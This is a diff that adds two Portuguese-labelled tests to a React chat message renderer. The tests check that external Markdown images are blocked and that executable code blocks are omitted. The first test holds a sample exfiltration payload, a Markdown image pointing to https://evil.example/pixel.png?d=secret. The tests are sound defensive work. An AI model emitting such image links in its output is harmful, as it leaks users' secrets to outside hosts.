@@ -141,4 +141,29 @@ describe("MessageContent links", () => {
     expect(screen.getByText("Propostas")).toBeInTheDocument();
     expect(screen.queryByText(/createSurface/i)).not.toBeInTheDocument();
   });
+
+  it("bloqueia imagens externas no Markdown para evitar tracking pixel e exfiltração", () => {
+    const { container } = render(
+      <MemoryRouter>
+        <MessageContent content={"![Tracker](https://evil.example/pixel.png?d=secret) ![Logo](/logo.png)"} />
+      </MemoryRouter>,
+    );
+
+    const imgs = Array.from(container.querySelectorAll("img"));
+    expect(imgs).toHaveLength(1);
+    expect(imgs[0]).toHaveAttribute("src", "/logo.png");
+    expect(screen.getByText("[Tracker]")).toBeInTheDocument();
+  });
+
+  it("omite blocos de código executável mesmo durante streaming", () => {
+    render(
+      <MemoryRouter>
+        <MessageContent content={"Resultado: **1060**\n\n```python\nprint(1060)\n```"} />
+      </MemoryRouter>,
+    );
+
+    expect(screen.getByText("1060")).toBeInTheDocument();
+    expect(screen.queryByText(/print\(1060\)/)).not.toBeInTheDocument();
+    expect(screen.getByText(/Bloco de código omitido por política de segurança/i)).toBeInTheDocument();
+  });
 });
